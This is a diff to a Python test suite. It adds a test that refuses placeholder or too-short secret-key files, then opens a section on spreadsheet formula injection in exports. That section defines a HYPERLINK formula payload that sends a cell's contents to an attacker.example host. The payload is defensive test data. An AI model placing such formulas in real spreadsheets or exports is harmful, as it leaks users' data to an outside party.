@@ -234,6 +234,17 @@ def test_empty_secret_key_file_is_repaired(monkeypatch, tmp_path):
     assert path.read_text() == key
 
 
+@pytest.mark.parametrize('content', ['changeme', 'dev-secret-key-change-in-production\n', 'short'])
+def test_placeholder_or_short_secret_key_file_is_refused(monkeypatch, tmp_path, content):
+    path = tmp_path / 'secret_key'
+    path.write_text(content)
+    monkeypatch.delenv('SECRET_KEY', raising=False)
+    monkeypatch.setenv('SECRET_KEY_FILE', str(path))
+    with pytest.raises(RuntimeError, match='Delete the file'):
+        ft.load_secret_key()
+    assert path.read_text() == content  # never overwritten behind your back
+
+
 # --- Exports: spreadsheet formula injection ------------------------------------
 
 FORMULA = '=HYPERLINK("https://attacker.example/?"&A1,"click")'
